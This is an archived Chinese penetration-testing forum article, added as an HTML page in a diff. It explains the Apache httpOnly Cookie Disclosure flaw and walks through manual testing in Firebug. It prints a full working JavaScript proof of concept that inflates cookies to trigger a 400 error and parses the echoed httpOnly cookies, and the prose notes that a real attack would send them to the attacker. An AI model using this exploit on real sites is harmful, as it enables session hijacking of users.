@@ -1,0 +1,201 @@
+<!DOCTYPE html>
+<html lang="zh-CN">
+
+<head>
+
+<meta charset="utf-8">
+
+<title>Apache httpOnly Cookie Disclosure原理演示及利用代码</title>
+
+<style>
+
+body{
+
+    max-width:960px;
+
+    margin:40px auto;
+
+    font-family:Arial,sans-serif;
+
+    line-height:1.8;
+
+}
+
+img{
+
+    max-width:100%;
+
+}
+
+pre{
+
+    overflow:auto;
+
+}
+
+code{
+
+    background:#f5f5f5;
+
+    padding:2px 5px;
+
+}
+
+.meta{
+
+    color:#666;
+
+    margin-bottom:20px;
+
+}
+
+hr{
+
+    margin:20px 0;
+
+}
+
+</style>
+
+</head>
+
+<body>
+
+<p>
+
+<a href="../index.html">← 返回首页</a>
+
+</p>
+
+<h1>Apache httpOnly Cookie Disclosure原理演示及利用代码</h1>
+
+<div class="meta">
+
+作者：lmy
+
+<br>
+
+发布时间：2013-01-23 14:03:49
+
+<br>
+
+浏览：11014
+
+&nbsp;&nbsp;
+
+评论：28
+
+</div>
+
+<hr>
+
+
+                  <!-- Entry content -->
+                    <div class="entry_content">
+<h1 class="entry_title entry-title">Apache httpOnly Cookie Disclosure原理演示及利用代码</h1>
+</div>
+ <!-- Full meta -->
+                    <div class="full_meta clearfix">
+                        <span class="meta_format"><i class="fa fa-file-text"></i></span>
+<span class="meta_date date updated">2013-01-23 14:03:49</span>
+<span class="meta_comments"><a href="articles-21760.html#comments">28</a></span>
+                        <span class="meta_author"><a href="members-profile-5537.html" title="lmy" rel="author" class="article-meta-data"><i class="fa fa-user"></i>lmy</a></span>
+                        <span class="meta_eyes">11014</span>
+                                                                    </div><!-- End Full meta -->
+<div class="entry_content">
+
+                    <div class="dropcap"><br>
+<br>
+<strong><font size="4">原理</font></strong>：<br>
+由于XSS漏洞危害受到越来越多人的重视，现在很多站点以及一些成熟的cms为了防止出现xss漏洞来盗取用户cookie的问题，都采用给cookie附上httponly的属性，来禁止js获取用户的cookie，来降低xss的危害，而Apache HTTP Server在对HTTP状态代码400的默认错误响应的实现上存在缺陷，这一缺陷刚好可以用来绕过cookie的这个httponly的属性，最终导致Cookie信息泄露。<br>
+<strong><font size="4">漏洞成因</font></strong>：<br>
+&nbsp; &nbsp; &nbsp; &nbsp; 当apache接收到一个大于4k的cookie的时候，会返回一个400的错误，并且把所有的cookie完整的在页面当中显示出来，提示这个cookie过大，那么我们的攻击方式便是利用xss，给用户在正常的cookie的基础上再增加一些无用的cookie，使用户的cookie大于4k，然后js再发包请求一次网站，这时apache返回的响应就是400，并把cookie显示出来，这是我们只要用js正则匹配出正常的cookie即可，由于不是js直接获取cookie，而只是正则匹配出返回的字符串而已，便相当于绕过了cookie的httponly的属性，完整的攻击需要加上把匹配的字符串再发送到自己的一个接受文件当中即可。<br>
+<strong><font size="4">测试方法</font></strong>：<br>
+&nbsp; &nbsp; &nbsp; &nbsp; 当安全测试人员利用Nessus等漏洞扫描器发现测试对象存在Apache httpOnly Cookie Disclosure漏洞时，我们便可以利用手工进行更详细的测试，以下是某次渗透测试发现的Apache httpOnly Cookie Disclosure漏洞的主机！<br>
+要测试该漏洞首先需要安装firebug这一firefox的插件，这里不在赘述安装过程，本文的重点是阐述如何进行该漏洞的手工测试。<br>
+第一步：安装firebug插件；<br>
+第二步：在firefox地址栏里面访问存在Apache httpOnly Cookie Disclosure漏洞的网站链接，并且调出firebug插件（按F12可调出firebug插件）；<br>
+第三步：在firebug的运行对话框中输入如下代码：<div id="code0"><pre><code>// Source: https://gist.github.com/1955a1c28324d4724b7b/7fe51f2a66c1d4a40a736540b3ad3fde02b7fb08&nbsp;&nbsp;<br>
+// Most browsers limit cookies to 4k characters, so we need multiple&nbsp;&nbsp;<br>
+function setCookies (good) {&nbsp;&nbsp;<br>
+&nbsp; &nbsp; // Construct string for cookie value&nbsp;&nbsp;<br>
+&nbsp; &nbsp; var str = "";&nbsp;&nbsp;<br>
+&nbsp; &nbsp; for (var i=0; i&lt; 819; i++) {&nbsp;&nbsp;<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;str += "x";&nbsp;&nbsp;<br>
+&nbsp; &nbsp; }&nbsp;&nbsp;<br>
+&nbsp; &nbsp; // Set cookies&nbsp;&nbsp;<br>
+&nbsp; &nbsp; for (i = 0; i &lt; 10; i++) {&nbsp;&nbsp;<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;// Expire evil cookie&nbsp;&nbsp;<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;if (good) {&nbsp;&nbsp;<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;var cookie = "xss"+i+"=;expires="+new Date(+new Date()-1).toUTCString()+"; path=/;";&nbsp;&nbsp;<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;}&nbsp;&nbsp;<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;// Set evil cookie&nbsp;&nbsp;<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;else {&nbsp;&nbsp;<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;var cookie = "xss"+i+"="+str+";path=/";&nbsp;&nbsp;<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;}&nbsp;&nbsp;<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;document.cookie = cookie;&nbsp;&nbsp;<br>
+&nbsp; &nbsp; }&nbsp;&nbsp;<br>
+}&nbsp;&nbsp;<br>
+function makeRequest() {&nbsp;&nbsp;<br>
+&nbsp; &nbsp; setCookies();&nbsp;&nbsp;<br>
+&nbsp; &nbsp; function parseCookies () {&nbsp;&nbsp;<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;var cookie_dict = {};&nbsp;&nbsp;<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;// Only react on 400 status&nbsp;&nbsp;<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;if (xhr.readyState === 4 &amp;&amp; xhr.status === 400) {&nbsp;&nbsp;<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;// Replace newlines and match &lt;pre&gt; content&nbsp;&nbsp;<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;var content = xhr.responseText.replace(/\r|\n/g,'').match(/&lt;pre&gt;(.+)&lt;\/pre&gt;/);&nbsp;&nbsp;<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;if (content.length) {&nbsp;&nbsp;<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp; // Remove Cookie: prefix&nbsp;&nbsp;<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp; content = content[1].replace("Cookie: ", "");&nbsp;&nbsp;<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp; var cookies = content.replace(/xss\d=x+;?/g, '').split(/;/g);&nbsp;&nbsp;<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp; // Add cookies to object&nbsp;&nbsp;<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp; for (var i=0; i&lt;cookies.length; i++) {&nbsp;&nbsp;<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;var s_c = cookies[i].split('=',2);&nbsp;&nbsp;<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;cookie_dict[s_c[0]] = s_c[1];&nbsp;&nbsp;<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp; }&nbsp;&nbsp;<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;}&nbsp;&nbsp;<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;// Unset malicious cookies&nbsp;&nbsp;<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;setCookies(true);&nbsp;&nbsp;<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;alert(JSON.stringify(cookie_dict));&nbsp;&nbsp;<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;}&nbsp;&nbsp;<br>
+&nbsp; &nbsp; }&nbsp;&nbsp;<br>
+&nbsp; &nbsp; // Make XHR request&nbsp;&nbsp;<br>
+&nbsp; &nbsp; var xhr = new XMLHttpRequest();&nbsp;&nbsp;<br>
+&nbsp; &nbsp; xhr.onreadystatechange = parseCookies;&nbsp;&nbsp;<br>
+&nbsp; &nbsp; xhr.open("GET", "/", true);&nbsp;&nbsp;<br>
+&nbsp; &nbsp; xhr.send(null);&nbsp;&nbsp;<br>
+}&nbsp;&nbsp;<br>
+makeRequest();</code></pre></div>点击运行，如果测试对象存在Apache httpOnly Cookie Disclosure漏洞，即会显示出当前cookie信息！<br>
+<br>
+以上测试代码详细链接地址如下：<br>
+<a href="https://www.t00ls.com/link.html?url=https%3A%2F%2Fwww.exploit-db.com%2Fexploits%2F18442%2F" target="_blank">http://www.exploit-db.com/exploits/18442/</a><br>
+<br>
+<br>
+神啊，居然要封号了......不淡定了.....</div>
+</div>
+<!-- End Entry content -->
+<div class="bottom_wrapper">
+                    <!-- Entry categories -->
+            	<div class="entry_tags categories">
+                	<span><i class="fa fa-folder-open"></i> 类别</span>
+<a href="Penetration-articles.html">渗透测试</a></div>
+<!-- End Entry categories -->
+                </div>
+    <div>
+<!-- Panel title -->
+<div class="panel_title">
+        <h4>关于作者</h4>
+    </div>
+</div>
+<!-- Author box -->
+<div class="author_box"><img src="https://www.t00ls.com/uc_server/data/avatar/000/00/55/37_avatar_middle.jpg" class="dzavatar"><div class="description"><a class="bio" href="members-profile-5537.html"><span>lmy</span></a><span class="posts">91篇文章</span><span class="posts">845篇回复</span><span class="verify"><img src="/images/certification.png" alt="深圳市计算机安全应急服务中心 安全工程师" title="深圳市计算机安全应急服务中心 安全工程师"></span>
+        <p><span class="vcard author"><span class="fn"></span></span></p>
+        <ul class="social_icons">
+                                </ul>
+    </div>
+</div>
+
+
+</body>
+
+</html>
